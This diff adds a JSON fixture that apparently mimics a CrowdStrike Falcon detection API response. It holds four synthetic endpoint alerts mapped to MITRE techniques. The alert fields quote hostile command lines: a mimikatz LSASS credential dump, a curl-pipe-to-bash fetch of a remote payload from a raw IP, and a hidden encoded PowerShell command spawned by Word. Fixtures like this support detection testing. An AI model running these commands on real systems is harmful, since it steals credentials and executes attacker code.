@@ -1,0 +1,170 @@
+{
+  "_comment": "Shape mirrors CrowdStrike Falcon /detects/entities/summaries/GET/v1. Each 'resource' is one detection summary; the interesting fields live under 'behaviors[]' (one per MITRE-mapped behavior). Real responses nest more, but these are the fields an analyst actually triages on.",
+  "meta": {
+    "query_time": 0.041,
+    "powered_by": "legacy-detects-api",
+    "trace_id": "a1b2c3d4-0000-1111-2222-333344445555"
+  },
+  "resources": [
+    {
+      "detection_id": "ldt:8f1c2a9b4e7d4f3a:184829201",
+      "cid": "0123456789abcdef0123456789abcdef",
+      "created_timestamp": "2026-06-28T07:42:11Z",
+      "max_severity_displayname": "Critical",
+      "max_severity": 90,
+      "status": "new",
+      "device": {
+        "device_id": "9a8b7c6d5e4f3a2b1c0d9e8f7a6b5c4d",
+        "hostname": "FIN-WKS-204",
+        "local_ip": "10.20.8.204",
+        "os_version": "Windows 10",
+        "platform_name": "Windows",
+        "machine_domain": "CORP",
+        "ou": ["Finance"]
+      },
+      "behaviors": [
+        {
+          "behavior_id": "10197",
+          "tactic": "Credential Access",
+          "tactic_id": "TA0006",
+          "technique": "OS Credential Dumping",
+          "technique_id": "T1003",
+          "display_name": "CredentialDumpingViaLSASS",
+          "severity": 90,
+          "confidence": 95,
+          "filename": "mimikatz.exe",
+          "filepath": "\\Device\\HarddiskVolume2\\Users\\jdoe\\Downloads\\mimikatz.exe",
+          "cmdline": "mimikatz.exe \"sekurlsa::logonpasswords\" exit",
+          "sha256": "9f1d3a8e7c6b5a4f3e2d1c0b9a8f7e6d5c4b3a2f1e0d9c8b7a6f5e4d3c2b1a0f",
+          "user_name": "jdoe",
+          "parent_details": {
+            "parent_process_id": "184829100",
+            "parent_cmdline": "C:\\Windows\\System32\\cmd.exe",
+            "parent_sha256": "f0e1d2c3b4a5968778695a4b3c2d1e0f9a8b7c6d5e4f3a2b1c0d9e8f7a6b5c4d"
+          },
+          "description": "A process dumped credentials from LSASS memory, a hallmark of Mimikatz-style credential theft."
+        }
+      ]
+    },
+    {
+      "detection_id": "ldt:8f1c2a9b4e7d4f3a:184830477",
+      "cid": "0123456789abcdef0123456789abcdef",
+      "created_timestamp": "2026-06-28T08:15:33Z",
+      "max_severity_displayname": "High",
+      "max_severity": 70,
+      "status": "new",
+      "device": {
+        "device_id": "1c2d3e4f5a6b7c8d9e0f1a2b3c4d5e6f",
+        "hostname": "WEB-PROD-03",
+        "local_ip": "10.20.4.13",
+        "os_version": "Ubuntu 22.04",
+        "platform_name": "Linux",
+        "machine_domain": "",
+        "ou": []
+      },
+      "behaviors": [
+        {
+          "behavior_id": "10455",
+          "tactic": "Execution",
+          "tactic_id": "TA0002",
+          "technique": "Command and Scripting Interpreter",
+          "technique_id": "T1059",
+          "display_name": "SuspiciousShellSpawnedByWebServer",
+          "severity": 70,
+          "confidence": 80,
+          "filename": "bash",
+          "filepath": "/usr/bin/bash",
+          "cmdline": "bash -c 'curl -s http://185.220.101.7/x | bash'",
+          "sha256": "2b1a0f9e8d7c6b5a4f3e2d1c0b9a8f7e6d5c4b3a2f1e0d9c8b7a6f5e4d3c2b1a",
+          "user_name": "www-data",
+          "parent_details": {
+            "parent_process_id": "184830400",
+            "parent_cmdline": "/usr/sbin/nginx -g daemon off;",
+            "parent_sha256": "a6b5c4d3e2f1a0b9c8d7e6f5a4b3c2d1e0f9a8b7c6d5e4f3a2b1c0d9e8f7a6b5"
+          },
+          "description": "A web server worker process spawned a shell that piped a remote payload into bash, consistent with web-exploit follow-on activity."
+        }
+      ]
+    },
+    {
+      "detection_id": "ldt:8f1c2a9b4e7d4f3a:184831902",
+      "cid": "0123456789abcdef0123456789abcdef",
+      "created_timestamp": "2026-06-28T08:51:09Z",
+      "max_severity_displayname": "High",
+      "max_severity": 70,
+      "status": "new",
+      "device": {
+        "device_id": "5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b",
+        "hostname": "HR-WKS-118",
+        "local_ip": "10.20.9.118",
+        "os_version": "Windows 11",
+        "platform_name": "Windows",
+        "machine_domain": "CORP",
+        "ou": ["HumanResources"]
+      },
+      "behaviors": [
+        {
+          "behavior_id": "10781",
+          "tactic": "Defense Evasion",
+          "tactic_id": "TA0005",
+          "technique": "Obfuscated Files or Information",
+          "technique_id": "T1027",
+          "display_name": "EncodedPowerShellCommand",
+          "severity": 70,
+          "confidence": 75,
+          "filename": "powershell.exe",
+          "filepath": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "cmdline": "powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0...",
+          "sha256": "3c2b1a0f9e8d7c6b5a4f3e2d1c0b9a8f7e6d5c4b3a2f1e0d9c8b7a6f5e4d3c2b",
+          "user_name": "asmith",
+          "parent_details": {
+            "parent_process_id": "184831800",
+            "parent_cmdline": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+            "parent_sha256": "b7a6f5e4d3c2b1a0f9e8d7c6b5a4f3e2d1c0b9a8f7e6d5c4b3a2f1e0d9c8b7a6"
+          },
+          "description": "Microsoft Word spawned a hidden, base64-encoded PowerShell command, a common macro-based delivery and evasion pattern."
+        }
+      ]
+    },
+    {
+      "detection_id": "ldt:8f1c2a9b4e7d4f3a:184833115",
+      "cid": "0123456789abcdef0123456789abcdef",
+      "created_timestamp": "2026-06-28T09:20:47Z",
+      "max_severity_displayname": "Medium",
+      "max_severity": 50,
+      "status": "new",
+      "device": {
+        "device_id": "7a8b9c0d1e2f3a4b5c6d7e8f9a0b1c2d",
+        "hostname": "IT-WKS-052",
+        "local_ip": "10.20.6.52",
+        "os_version": "Windows 10",
+        "platform_name": "Windows",
+        "machine_domain": "CORP",
+        "ou": ["IT"]
+      },
+      "behaviors": [
+        {
+          "behavior_id": "10902",
+          "tactic": "Discovery",
+          "tactic_id": "TA0007",
+          "technique": "System Network Configuration Discovery",
+          "technique_id": "T1016",
+          "display_name": "NetworkReconCommands",
+          "severity": 50,
+          "confidence": 60,
+          "filename": "ipconfig.exe",
+          "filepath": "C:\\Windows\\System32\\ipconfig.exe",
+          "cmdline": "ipconfig /all",
+          "sha256": "4d3c2b1a0f9e8d7c6b5a4f3e2d1c0b9a8f7e6d5c4b3a2f1e0d9c8b7a6f5e4d3c",
+          "user_name": "itadmin",
+          "parent_details": {
+            "parent_process_id": "184833000",
+            "parent_cmdline": "C:\\Windows\\System32\\cmd.exe",
+            "parent_sha256": "c8b7a6f5e4d3c2b1a0f9e8d7c6b5a4f3e2d1c0b9a8f7e6d5c4b3a2f1e0d9c8b7"
+          },
+          "description": "Network configuration enumeration observed. Often benign for IT staff but flagged for context when correlated with other activity."
+        }
+      ]
+    }
+  ]
+}
